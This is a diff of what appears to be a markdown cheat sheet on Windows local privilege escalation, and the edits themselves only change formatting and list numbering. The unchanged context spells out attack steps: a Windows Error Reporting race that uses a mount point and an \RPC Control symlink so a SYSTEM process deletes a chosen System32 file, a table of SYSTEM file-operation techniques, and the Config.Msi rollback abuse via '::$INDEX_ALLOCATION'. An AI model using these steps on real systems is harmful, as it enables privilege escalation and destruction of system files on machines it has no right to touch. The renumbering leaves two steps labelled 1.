@@ -34,6 +34,7 @@ HKLM\Software\Microsoft\Windows\Windows Error Reporting\DynamicEtwSessions
 ```
 
 **Steps:**
+
 1. Monitor `%LOCALAPPDATA%\Temp` for `{GUID}` subdir creation:
 ```powershell
 $watcher = New-Object System.IO.FileSystemWatcher "%LOCALAPPDATA%\Temp", "*"
@@ -41,11 +42,11 @@ $watcher.NotifyFilter = [System.IO.NotifyFilters]::DirectoryName
 $watcher.EnableRaisingEvents = $true
 Register-ObjectEvent $watcher Created -Action { Write-Host "Created: $($Event.SourceEventArgs.FullPath)" }
 ```
-2. Trigger WER: `powershell -Command "[Environment]::FailFast('Error')"`
-3. Delete `.buf.etl` immediately after appears → forces `MoveFileW` failure
-4. Convert `{GUID}` dir to mount point → `\RPC Control`
-5. Create object manager symlink: `\RPC Control\<session>.buf.etl` → `\??\C:\Windows\System32\<target>`
-6. SYSTEM `DeleteFileW` follows mount point → object symlink → deletes target
+1. Trigger WER: `powershell -Command "[Environment]::FailFast('Error')"`
+2. Delete `.buf.etl` immediately after appears → forces `MoveFileW` failure
+3. Convert `{GUID}` dir to mount point → `\RPC Control`
+4. Create object manager symlink: `\RPC Control\<session>.buf.etl` → `\??\C:\Windows\System32\<target>`
+5. SYSTEM `DeleteFileW` follows mount point → object symlink → deletes target
 
 Note: hardlink mitigations on Windows 10 20H1+ require mount point + `\RPC Control` symlink chain. Standard users can create object manager symlinks in `\RPC Control` w/o elevation.
 
@@ -111,7 +112,7 @@ rundll32 printui.dll,PrintUIEntry /ia /m "<DriverName>" /f "<path-to-modified-IN
 **Techniques summary:**
 
 | Technique | Description |
-|---|---|
+| ---|---|
 | RPC-triggered SYSTEM file ops | Low-priv sends data via RPC → SYSTEM writes/deletes |
 | Directory junction attack | `C:\Sysmon` junction redirects SYSTEM I/O |
 | DACL race condition | Open handle before `SetFileSecurity` applies restrictive ACL |
@@ -163,6 +164,7 @@ Windows Installer stores rollback data in `C:\Config.Msi` (`.rbs` changes, `.rbf
 ```
 
 **Between stages: trigger arb folder delete on `C:\Config.Msi`** via one of:
+
 - Direct arb folder delete
 - Arb file delete: pass `C:\Config.Msi::$INDEX_ALLOCATION` (NTFS ADS trick: deletes folder via `DeleteFileW`)
 - Folder contents delete: junction + oplock chain
@@ -207,6 +209,7 @@ Test-Path "C:\Config.Msi"
 ```
 
 Notes:
+
 - Generic — works w/ ANY arb file/folder delete/move/rename primitive running as SYSTEM
 - Two-stage variant eliminates race conditions
 - `::$INDEX_ALLOCATION` converts file delete to folder delete on NTFS
